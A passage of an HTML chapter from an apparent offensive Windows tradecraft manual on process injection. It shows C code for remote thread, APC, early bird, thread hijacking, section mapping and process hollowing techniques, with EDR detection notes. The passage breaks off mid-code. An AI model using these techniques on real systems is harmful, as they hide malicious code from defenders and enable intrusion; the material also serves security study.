@@ -1,0 +1,495 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Process Injection · Malek Abbes</title>
+<meta name="description" content="Classic, APC, thread hijacking, section mapping, early bird, hollowing.">
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Crect width='32' height='32' fill='%23d23c33'/%3E%3Ctext x='16' y='23' font-family='Georgia,serif' font-size='20' fill='%23f4f1e8' text-anchor='middle'%3ER%3C/text%3E%3C/svg%3E">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&family=JetBrains+Mono:wght@400;500;600;700&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="assets/style.css">
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<div id="progress"></div>
+<header class="topbar">
+  <a class="brand" href="index.html">RING3 <span class="arrow">&#8594;</span> RING0</a>
+  <nav class="topnav">
+    <a href="index.html">Contents</a>
+    <a href="glossary.html">Glossary</a>
+    <a href="resources.html">Resources</a>
+    <a href="https://xmalekk.github.io/">Portfolio</a>
+    <a href="https://github.com/xMalekk/windows-internals">Source</a>
+  </nav>
+</header>
+<div class="layout">
+<aside class="rail-left"><div class="rail-head">Field Manual &middot; Contents</div><div class="rail-part">Begin Here</div><ul><li><a href="00-introduction.html"><span class="n">00</span><span>Introduction: The Descent</span></a></li></ul><div class="rail-part">Part I · Foundations</div><ul><li><a href="01-windows-architecture.html"><span class="n">01</span><span>Windows Architecture</span></a></li><li><a href="02-processes-threads-memory.html"><span class="n">02</span><span>Processes, Threads &amp; Memory</span></a></li><li><a href="03-pe-format.html"><span class="n">03</span><span>The PE Format</span></a></li><li><a href="04-dlls-and-loading.html"><span class="n">04</span><span>DLLs &amp; The Loader</span></a></li><li><a href="05-windows-apis-and-syscalls.html"><span class="n">05</span><span>Windows APIs &amp; The Syscall Path</span></a></li></ul><div class="rail-part">Part II · The Defensive Landscape</div><ul><li><a href="06-edr-architecture.html"><span class="n">06</span><span>EDR Architecture</span></a></li><li><a href="07-user-mode-hooks.html"><span class="n">07</span><span>User-Mode Hooking</span></a></li><li><a href="08-kernel-defenses.html"><span class="n">08</span><span>Kernel-Mode Defenses</span></a></li><li><a href="09-etw.html"><span class="n">09</span><span>ETW (Event Tracing for Windows)</span></a></li><li><a href="10-amsi.html"><span class="n">10</span><span>AMSI &amp; Script-Level Defenses</span></a></li></ul><div class="rail-part">Part III · Offensive Tradecraft</div><ul><li><a href="11-shellcode-and-loaders.html"><span class="n">11</span><span>Shellcode &amp; Loaders</span></a></li><li><a href="12-process-injection.html" class="active"><span class="n">12</span><span>Process Injection</span></a></li><li><a href="13-module-stomping.html"><span class="n">13</span><span>Module Stomping &amp; DLL Hollowing</span></a></li><li><a href="14-syscalls.html"><span class="n">14</span><span>Direct &amp; Indirect Syscalls</span></a></li><li><a href="15-unhooking.html"><span class="n">15</span><span>Unhooking Techniques</span></a></li><li><a href="16-call-stack-spoofing.html"><span class="n">16</span><span>Call Stack Spoofing</span></a></li><li><a href="17-sleep-obfuscation.html"><span class="n">17</span><span>Sleep Obfuscation</span></a></li><li><a href="18-amsi-etw-bypass.html"><span class="n">18</span><span>AMSI &amp; ETW Bypasses</span></a></li><li><a href="19-c2-frameworks.html"><span class="n">19</span><span>C2 Frameworks &amp; Infrastructure</span></a></li></ul><div class="rail-part">Part IV · Delivery &amp; Post-Exploitation</div><ul><li><a href="20-initial-access.html"><span class="n">20</span><span>Initial Access &amp; Delivery</span></a></li><li><a href="21-post-exploitation.html"><span class="n">21</span><span>Post-Exploitation Tradecraft</span></a></li></ul><div class="rail-part">Part V · Exploit Development</div><ul><li><a href="22-exploit-dev-foundations.html"><span class="n">22</span><span>Exploit Development Foundations</span></a></li></ul><div class="rail-part">Reference</div><ul><li><a href="glossary.html"><span class="n">§</span><span>Glossary</span></a></li><li><a href="resources.html"><span class="n">§</span><span>Resources</span></a></li></ul></aside>
+<main id="main" class="chapter">
+  <nav class="lessonbar"><a href="11-shellcode-and-loaders.html">&#8592; Shellcode &amp; Loaders</a><a href="13-module-stomping.html">Module Stomping &amp; DLL Hollowing &#8594;</a></nav>
+  <span class="kicker">Part III · OFFENSIVE TRADECRAFT · Chapter 12 &middot; 10 min read</span>
+  <h1>Process Injection</h1>
+  <article class="prose">
+<p>Process injection is running your code inside another process. The goal: your shellcode/beacon operates under the identity and context of a legitimate process, making it harder to detect and attribute.</p>
+<h2 id="why-inject">Why Inject?</h2>
+<div class="highlight"><pre><span></span><code>Without injection:
+  malware.exe (PID 1234) → connects to C2, dumps creds, moves laterally
+  EDR sees: unknown process doing bad things → flag, kill
+
+With injection:
+  explorer.exe (PID 5678) → connects to C2, dumps creds, moves laterally
+  EDR sees: explorer.exe doing... network stuff? Accessing LSASS? Hmm.
+</code></pre></div>
+
+<p>Injection also lets you:</p>
+<ul>
+<li>Bypass per-process firewalling rules (inject into a process allowed to access the internet)</li>
+<li>Survive your initial payload being killed (beacon lives in another process)</li>
+<li>Access another process's memory space (read its secrets)</li>
+<li>Run in a process with higher integrity/privileges</li>
+</ul>
+<h2 id="technique-1-classic-remote-thread-injection">Technique 1: Classic Remote Thread Injection</h2>
+<p>The most basic and most detected technique. Four API calls:</p>
+<div class="highlight"><pre><span></span><code><span class="c1">// Target: explorer.exe</span>
+<span class="n">HANDLE</span><span class="w"> </span><span class="n">hProc</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">OpenProcess</span><span class="p">(</span><span class="n">PROCESS_ALL_ACCESS</span><span class="p">,</span><span class="w"> </span><span class="n">FALSE</span><span class="p">,</span><span class="w"> </span><span class="n">explorer_pid</span><span class="p">);</span>
+
+<span class="c1">// 1. Allocate memory in the target</span>
+<span class="n">LPVOID</span><span class="w"> </span><span class="n">remote_addr</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">VirtualAllocEx</span><span class="p">(</span><span class="n">hProc</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="n">shellcode_size</span><span class="p">,</span>
+<span class="w">                                     </span><span class="n">MEM_COMMIT</span><span class="w"> </span><span class="o">|</span><span class="w"> </span><span class="n">MEM_RESERVE</span><span class="p">,</span><span class="w"> </span><span class="n">PAGE_READWRITE</span><span class="p">);</span>
+
+<span class="c1">// 2. Write shellcode into target</span>
+<span class="n">WriteProcessMemory</span><span class="p">(</span><span class="n">hProc</span><span class="p">,</span><span class="w"> </span><span class="n">remote_addr</span><span class="p">,</span><span class="w"> </span><span class="n">shellcode</span><span class="p">,</span><span class="w"> </span><span class="n">shellcode_size</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">);</span>
+
+<span class="c1">// 3. Change memory to executable</span>
+<span class="n">DWORD</span><span class="w"> </span><span class="n">old</span><span class="p">;</span>
+<span class="n">VirtualProtectEx</span><span class="p">(</span><span class="n">hProc</span><span class="p">,</span><span class="w"> </span><span class="n">remote_addr</span><span class="p">,</span><span class="w"> </span><span class="n">shellcode_size</span><span class="p">,</span><span class="w"> </span><span class="n">PAGE_EXECUTE_READ</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">old</span><span class="p">);</span>
+
+<span class="c1">// 4. Create a thread in the target that runs the shellcode</span>
+<span class="n">HANDLE</span><span class="w"> </span><span class="n">hThread</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">CreateRemoteThread</span><span class="p">(</span><span class="n">hProc</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">,</span>
+<span class="w">                                     </span><span class="p">(</span><span class="n">LPTHREAD_START_ROUTINE</span><span class="p">)</span><span class="n">remote_addr</span><span class="p">,</span>
+<span class="w">                                     </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">);</span>
+<span class="n">WaitForSingleObject</span><span class="p">(</span><span class="n">hThread</span><span class="p">,</span><span class="w"> </span><span class="n">INFINITE</span><span class="p">);</span>
+</code></pre></div>
+
+<p><strong>Detection surface:</strong></p>
+<ul>
+<li><code>OpenProcess</code> with <code>PROCESS_ALL_ACCESS</code> on another process → object callback, ETW</li>
+<li><code>VirtualAllocEx</code> in another process → hooked, logged</li>
+<li><code>WriteProcessMemory</code> → hooked, logged</li>
+<li><code>VirtualProtectEx</code> to executable → hooked, logged</li>
+<li><code>CreateRemoteThread</code> → kernel callback fires, Sysmon Event 8</li>
+</ul>
+<p>Every single call is monitored. This is a training exercise, not an OPSEC technique.</p>
+<h2 id="technique-2-apc-injection">Technique 2: APC Injection</h2>
+<p>Instead of creating a new thread (which is very suspicious), queue your shellcode as an <strong>Asynchronous Procedure Call (APC)</strong> on an existing thread.</p>
+<p>An APC executes when the target thread enters an <strong>alertable wait state</strong> (calls <code>SleepEx</code>, <code>WaitForSingleObjectEx</code>, <code>SignalObjectAndWait</code>, etc.).</p>
+<div class="highlight"><pre><span></span><code><span class="c1">// 1. Find a thread in the target process</span>
+<span class="n">HANDLE</span><span class="w"> </span><span class="n">hProc</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">OpenProcess</span><span class="p">(</span><span class="n">PROCESS_ALL_ACCESS</span><span class="p">,</span><span class="w"> </span><span class="n">FALSE</span><span class="p">,</span><span class="w"> </span><span class="n">target_pid</span><span class="p">);</span>
+
+<span class="c1">// 2. Allocate + write shellcode (same as before)</span>
+<span class="n">LPVOID</span><span class="w"> </span><span class="n">addr</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">VirtualAllocEx</span><span class="p">(</span><span class="n">hProc</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="n">sc_size</span><span class="p">,</span><span class="w"> </span><span class="n">MEM_COMMIT</span><span class="p">,</span><span class="w"> </span><span class="n">PAGE_READWRITE</span><span class="p">);</span>
+<span class="n">WriteProcessMemory</span><span class="p">(</span><span class="n">hProc</span><span class="p">,</span><span class="w"> </span><span class="n">addr</span><span class="p">,</span><span class="w"> </span><span class="n">shellcode</span><span class="p">,</span><span class="w"> </span><span class="n">sc_size</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">);</span>
+<span class="n">VirtualProtectEx</span><span class="p">(</span><span class="n">hProc</span><span class="p">,</span><span class="w"> </span><span class="n">addr</span><span class="p">,</span><span class="w"> </span><span class="n">sc_size</span><span class="p">,</span><span class="w"> </span><span class="n">PAGE_EXECUTE_READ</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">old</span><span class="p">);</span>
+
+<span class="c1">// 3. Queue APC on a thread in the target</span>
+<span class="c1">// Must find an alertable thread - enumerate with Thread32First/Next</span>
+<span class="n">HANDLE</span><span class="w"> </span><span class="n">hThread</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">OpenThread</span><span class="p">(</span><span class="n">THREAD_SET_CONTEXT</span><span class="p">,</span><span class="w"> </span><span class="n">FALSE</span><span class="p">,</span><span class="w"> </span><span class="n">target_tid</span><span class="p">);</span>
+<span class="n">QueueUserAPC</span><span class="p">((</span><span class="n">PAPCFUNC</span><span class="p">)</span><span class="n">addr</span><span class="p">,</span><span class="w"> </span><span class="n">hThread</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">);</span>
+</code></pre></div>
+
+<p><strong>Problem:</strong> The target thread must enter an alertable wait. If it never does, your APC never runs. You may need to queue APCs on multiple threads and hope one enters an alertable state.</p>
+<p><strong>Detection:</strong> Still requires <code>OpenProcess</code>, <code>VirtualAllocEx</code>, <code>WriteProcessMemory</code>. <code>QueueUserAPC</code> is hooked. But no <code>CreateRemoteThread</code> - slightly stealthier.</p>
+<h2 id="technique-3-early-bird-injection">Technique 3: Early Bird Injection</h2>
+<p>Combines APC injection with process creation. Create a process <strong>suspended</strong>, queue your APC before EDR hooks are installed, then resume:</p>
+<div class="highlight"><pre><span></span><code><span class="n">STARTUPINFO</span><span class="w"> </span><span class="n">si</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">{</span><span class="w"> </span><span class="k">sizeof</span><span class="p">(</span><span class="n">si</span><span class="p">)</span><span class="w"> </span><span class="p">};</span>
+<span class="n">PROCESS_INFORMATION</span><span class="w"> </span><span class="n">pi</span><span class="p">;</span>
+
+<span class="c1">// 1. Create target process SUSPENDED</span>
+<span class="n">CreateProcess</span><span class="p">(</span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="s">"C:</span><span class="se">\\</span><span class="s">Windows</span><span class="se">\\</span><span class="s">System32</span><span class="se">\\</span><span class="s">svchost.exe"</span><span class="p">,</span>
+<span class="w">              </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="n">FALSE</span><span class="p">,</span><span class="w"> </span><span class="n">CREATE_SUSPENDED</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">si</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">pi</span><span class="p">);</span>
+
+<span class="c1">// 2. Allocate + write shellcode into the new process</span>
+<span class="n">LPVOID</span><span class="w"> </span><span class="n">addr</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">VirtualAllocEx</span><span class="p">(</span><span class="n">pi</span><span class="p">.</span><span class="n">hProcess</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="n">sc_size</span><span class="p">,</span><span class="w"> </span><span class="n">MEM_COMMIT</span><span class="p">,</span><span class="w"> </span><span class="n">PAGE_READWRITE</span><span class="p">);</span>
+<span class="n">WriteProcessMemory</span><span class="p">(</span><span class="n">pi</span><span class="p">.</span><span class="n">hProcess</span><span class="p">,</span><span class="w"> </span><span class="n">addr</span><span class="p">,</span><span class="w"> </span><span class="n">shellcode</span><span class="p">,</span><span class="w"> </span><span class="n">sc_size</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">);</span>
+<span class="n">VirtualProtectEx</span><span class="p">(</span><span class="n">pi</span><span class="p">.</span><span class="n">hProcess</span><span class="p">,</span><span class="w"> </span><span class="n">addr</span><span class="p">,</span><span class="w"> </span><span class="n">sc_size</span><span class="p">,</span><span class="w"> </span><span class="n">PAGE_EXECUTE_READ</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">old</span><span class="p">);</span>
+
+<span class="c1">// 3. Queue APC on the main thread (which hasn't started yet)</span>
+<span class="n">QueueUserAPC</span><span class="p">((</span><span class="n">PAPCFUNC</span><span class="p">)</span><span class="n">addr</span><span class="p">,</span><span class="w"> </span><span class="n">pi</span><span class="p">.</span><span class="n">hThread</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">);</span>
+
+<span class="c1">// 4. Resume - APC runs before the process's normal entry point</span>
+<span class="c1">//    AND potentially before EDR's hooks are installed</span>
+<span class="n">ResumeThread</span><span class="p">(</span><span class="n">pi</span><span class="p">.</span><span class="n">hThread</span><span class="p">);</span>
+</code></pre></div>
+
+<p><strong>Why it works:</strong> The APC is queued before the process starts executing. When the main thread resumes, it processes queued APCs before running the entry point. If the EDR's hook DLL isn't loaded yet, the shellcode runs un-hooked.</p>
+<p><strong>Detection:</strong> Modern EDRs hook from the kernel driver before any user-mode APC can run, closing this window. But the process creation in suspended state is itself an IOC.</p>
+<h2 id="technique-4-thread-hijacking">Technique 4: Thread Hijacking</h2>
+<p>Don't create any new thread or APC - hijack an existing thread by modifying its instruction pointer:</p>
+<div class="highlight"><pre><span></span><code><span class="c1">// 1. Open process and find a thread</span>
+<span class="n">HANDLE</span><span class="w"> </span><span class="n">hProc</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">OpenProcess</span><span class="p">(</span><span class="n">PROCESS_ALL_ACCESS</span><span class="p">,</span><span class="w"> </span><span class="n">FALSE</span><span class="p">,</span><span class="w"> </span><span class="n">target_pid</span><span class="p">);</span>
+<span class="n">HANDLE</span><span class="w"> </span><span class="n">hThread</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">OpenThread</span><span class="p">(</span><span class="n">THREAD_ALL_ACCESS</span><span class="p">,</span><span class="w"> </span><span class="n">FALSE</span><span class="p">,</span><span class="w"> </span><span class="n">target_tid</span><span class="p">);</span>
+
+<span class="c1">// 2. Allocate + write shellcode</span>
+<span class="n">LPVOID</span><span class="w"> </span><span class="n">addr</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">VirtualAllocEx</span><span class="p">(</span><span class="n">hProc</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="n">sc_size</span><span class="p">,</span><span class="w"> </span><span class="n">MEM_COMMIT</span><span class="p">,</span><span class="w"> </span><span class="n">PAGE_READWRITE</span><span class="p">);</span>
+<span class="n">WriteProcessMemory</span><span class="p">(</span><span class="n">hProc</span><span class="p">,</span><span class="w"> </span><span class="n">addr</span><span class="p">,</span><span class="w"> </span><span class="n">shellcode</span><span class="p">,</span><span class="w"> </span><span class="n">sc_size</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">);</span>
+<span class="n">VirtualProtectEx</span><span class="p">(</span><span class="n">hProc</span><span class="p">,</span><span class="w"> </span><span class="n">addr</span><span class="p">,</span><span class="w"> </span><span class="n">sc_size</span><span class="p">,</span><span class="w"> </span><span class="n">PAGE_EXECUTE_READ</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">old</span><span class="p">);</span>
+
+<span class="c1">// 3. Suspend the target thread</span>
+<span class="n">SuspendThread</span><span class="p">(</span><span class="n">hThread</span><span class="p">);</span>
+
+<span class="c1">// 4. Get its context (registers)</span>
+<span class="n">CONTEXT</span><span class="w"> </span><span class="n">ctx</span><span class="p">;</span>
+<span class="n">ctx</span><span class="p">.</span><span class="n">ContextFlags</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">CONTEXT_FULL</span><span class="p">;</span>
+<span class="n">GetThreadContext</span><span class="p">(</span><span class="n">hThread</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">ctx</span><span class="p">);</span>
+
+<span class="c1">// 5. Save original RIP (so shellcode can return to normal execution)</span>
+<span class="n">DWORD64</span><span class="w"> </span><span class="n">original_rip</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">ctx</span><span class="p">.</span><span class="n">Rip</span><span class="p">;</span>
+
+<span class="c1">// 6. Point RIP to shellcode</span>
+<span class="n">ctx</span><span class="p">.</span><span class="n">Rip</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">(</span><span class="n">DWORD64</span><span class="p">)</span><span class="n">addr</span><span class="p">;</span>
+
+<span class="c1">// 7. Set the modified context</span>
+<span class="n">SetThreadContext</span><span class="p">(</span><span class="n">hThread</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">ctx</span><span class="p">);</span>
+
+<span class="c1">// 8. Resume - thread now executes shellcode</span>
+<span class="n">ResumeThread</span><span class="p">(</span><span class="n">hThread</span><span class="p">);</span>
+</code></pre></div>
+
+<p><strong>Advantage:</strong> No thread creation, no APC - fewer IOCs. Just suspend/resume + context modification.</p>
+<p><strong>Disadvantage:</strong> If the shellcode doesn't restore the original thread context and return properly, the target process crashes. The shellcode must save registers, run its payload, restore registers, and jump back to <code>original_rip</code>.</p>
+<p><strong>Detection:</strong> <code>SuspendThread</code> + <code>GetThreadContext</code> + <code>SetThreadContext</code> on another process is monitored. <code>NtSetContextThread</code> is hooked.</p>
+<h2 id="technique-5-ntmapviewofsection-section-injection">Technique 5: NtMapViewOfSection (Section Injection)</h2>
+<p>Avoid <code>WriteProcessMemory</code> entirely by using shared memory sections:</p>
+<div class="highlight"><pre><span></span><code><span class="c1">// 1. Create a section (shared memory) with RWX permissions</span>
+<span class="n">HANDLE</span><span class="w"> </span><span class="n">hSection</span><span class="p">;</span>
+<span class="n">LARGE_INTEGER</span><span class="w"> </span><span class="n">maxSize</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">{</span><span class="w"> </span><span class="n">sc_size</span><span class="w"> </span><span class="p">};</span>
+<span class="n">NtCreateSection</span><span class="p">(</span><span class="o">&amp;</span><span class="n">hSection</span><span class="p">,</span><span class="w"> </span><span class="n">SECTION_ALL_ACCESS</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">maxSize</span><span class="p">,</span>
+<span class="w">                </span><span class="n">PAGE_EXECUTE_READWRITE</span><span class="p">,</span><span class="w"> </span><span class="n">SEC_COMMIT</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">);</span>
+
+<span class="c1">// 2. Map the section into YOUR process (writable)</span>
+<span class="n">PVOID</span><span class="w"> </span><span class="n">local_addr</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="nb">NULL</span><span class="p">;</span>
+<span class="n">SIZE_T</span><span class="w"> </span><span class="n">viewSize</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="mi">0</span><span class="p">;</span>
+<span class="n">NtMapViewOfSection</span><span class="p">(</span><span class="n">hSection</span><span class="p">,</span><span class="w"> </span><span class="n">GetCurrentProcess</span><span class="p">(),</span><span class="w"> </span><span class="o">&amp;</span><span class="n">local_addr</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="n">sc_size</span><span class="p">,</span>
+<span class="w">                   </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">viewSize</span><span class="p">,</span><span class="w"> </span><span class="n">ViewUnmap</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="n">PAGE_READWRITE</span><span class="p">);</span>
+
+<span class="c1">// 3. Map the SAME section into the TARGET process (executable)</span>
+<span class="n">PVOID</span><span class="w"> </span><span class="n">remote_addr</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="nb">NULL</span><span class="p">;</span>
+<span class="n">viewSize</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="mi">0</span><span class="p">;</span>
+<span class="n">NtMapViewOfSection</span><span class="p">(</span><span class="n">hSection</span><span class="p">,</span><span class="w"> </span><span class="n">hTarget</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">remote_addr</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="n">sc_size</span><span class="p">,</span>
+<span class="w">                   </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">viewSize</span><span class="p">,</span><span class="w"> </span><span class="n">ViewUnmap</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="n">PAGE_EXECUTE_READ</span><span class="p">);</span>
+
+<span class="c1">// 4. Write shellcode to YOUR local mapping</span>
+<span class="n">memcpy</span><span class="p">(</span><span class="n">local_addr</span><span class="p">,</span><span class="w"> </span><span class="n">shellcode</span><span class="p">,</span><span class="w"> </span><span class="n">sc_size</span><span class="p">);</span>
+<span class="c1">// The bytes appear in the target process too - it's shared memory</span>
+
+<span class="c1">// 5. Execute via APC or remote thread</span>
+<span class="n">QueueUserAPC</span><span class="p">((</span><span class="n">PAPCFUNC</span><span class="p">)</span><span class="n">remote_addr</span><span class="p">,</span><span class="w"> </span><span class="n">hTargetThread</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">);</span>
+
+<span class="c1">// 6. Unmap from your process</span>
+<span class="n">NtUnmapViewOfSection</span><span class="p">(</span><span class="n">GetCurrentProcess</span><span class="p">(),</span><span class="w"> </span><span class="n">local_addr</span><span class="p">);</span>
+</code></pre></div>
+
+<p><strong>Key difference:</strong> No <code>WriteProcessMemory</code> call - the write happens through shared memory. One fewer hooked API crossed.</p>
+<h2 id="technique-6-process-hollowing">Technique 6: Process Hollowing</h2>
+<p>Replace an entire legitimate process with your payload:</p>
+<div class="highlight"><pre><span></span><code><span class="n">STARTUPINFO</span><span class="w"> </span><span class="n">si</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">{</span><span class="w"> </span><span class="k">sizeof</span><span class="p">(</span><span class="n">si</span><span class="p">)</span><span class="w"> </span><span class="p">};</span>
+<span class="n">PROCESS_INFORMATION</span><span class="w"> </span><span class="n">pi</span><span class="p">;</span>
+
+<span class="c1">// 1. Create target process SUSPENDED</span>
+<span class="n">CreateProcess</span><span class="p">(</span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="s">"C:</span><span class="se">\\</span><span class="s">Windows</span><span class="se">\\</span><span class="s">System32</span><span class="se">\\</span><span class="s">svchost.exe"</span><span class="p">,</span>
+<span class="w">              </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="n">FALSE</span><span class="p">,</span><span class="w"> </span><span class="n">CREATE_SUSPENDED</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">si</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">pi</span><span class="p">);</span>
+
+<span class="c1">// 2. Get the PEB to find the image base</span>
+<span class="n">CONTEXT</span><span class="w"> </span><span class="n">ctx</span><span class="p">;</span>
+<span class="n">ctx</span><span class="p">.</span><span class="n">ContextFlags</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">CONTEXT_FULL</span><span class="p">;</span>
+<span class="n">GetThreadContext</span><span class="p">(</span><span class="n">pi</span><span class="p">.</span><span class="n">hThread</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">ctx</span><span class="p">);</span>
+
+<span class="c1">// Read PEB-&gt;ImageBaseAddress</span>
+<span class="n">PVOID</span><span class="w"> </span><span class="n">imageBase</span><span class="p">;</span>
+<span class="n">ReadProcessMemory</span><span class="p">(</span><span class="n">pi</span><span class="p">.</span><span class="n">hProcess</span><span class="p">,</span><span class="w"> </span><span class="p">(</span><span class="n">PVOID</span><span class="p">)(</span><span class="n">ctx</span><span class="p">.</span><span class="n">Rdx</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="mh">0x10</span><span class="p">),</span><span class="w"> </span><span class="o">&amp;</span><span class="n">imageBase</span><span class="p">,</span><span class="w"> </span><span class="k">sizeof</span><span class="p">(</span><span class="n">PVOID</span><span class="p">),</span><span class="w"> </span><span class="nb">NULL</span><span class="p">);</span>
+<span class="c1">// ctx.Rdx = PEB address on x64</span>
+
+<span class="c1">// 3. Unmap the original image</span>
+<span class="n">NtUnmapViewOfSection</span><span class="p">(</span><span class="n">pi</span><span class="p">.</span><span class="n">hProcess</span><span class="p">,</span><span class="w"> </span><span class="n">imageBase</span><span class="p">);</span>
+
+<span class="c1">// 4. Allocate memory at the same base address</span>
+<span class="n">PVOID</span><span class="w"> </span><span class="n">newBase</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">VirtualAllocEx</span><span class="p">(</span><span class="n">pi</span><span class="p">.</span><span class="n">hProcess</span><span class="p">,</span><span class="w"> </span><span class="n">imageBase</span><span class="p">,</span><span class="w"> </span><span class="n">payload_size</span><span class="p">,</span>
+<span class="w">                                </span><span class="n">MEM_COMMIT</span><span class="w"> </span><span class="o">|</span><span class="w"> </span><span class="n">MEM_RESERVE</span><span class="p">,</span><span class="w"> </span><span class="n">PAGE_EXECUTE_READWRITE</span><span class="p">);</span>
+
+<span class="c1">// 5. Write your PE (headers + sections)</span>
+<span class="n">WriteProcessMemory</span><span class="p">(</span><span class="n">pi</span><span class="p">.</span><span class="n">hProcess</span><span class="p">,</span><span class="w"> </span><span class="n">newBase</span><span class="p">,</span><span class="w"> </span><span class="n">payload_pe</span><span class="p">,</span><span class="w"> </span><span class="n">payload_headers_size</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">);</span>
+<span class="k">for</span><span class="w"> </span><span class="p">(</span><span class="kt">int</span><span class="w"> </span><span class="n">i</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="mi">0</span><span class="p">;</span><span class="w"> </span><span class="n">i</span><span class="w"> </span><span class="o">&lt;</span><span class="w"> </span><span class="n">num_sections</span><span class="p">;</span><span class="w"> </span><span class="n">i</span><span class="o">++</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="n">WriteProcessMemory</span><span class="p">(</span><span class="n">pi</span><span class="p">.</span><span class="n">hProcess</span><span class="p">,</span>
+<span class="w">                       </span><span class="p">(</span><span class="n">BYTE</span><span class="o">*</span><span class="p">)</span><span class="n">newBase</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">sections</span><span class="p">[</span><span class="n">i</span><span class="p">].</span><span class="n">VirtualAddress</span><span class="p">,</span>
+<span class="w">                       </span><span class="n">payload_data</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">sections</span><span class="p">[</span><span class="n">i</span><span class="p">].</span><span class="n">PointerToRawData</span><span class="p">,</span>
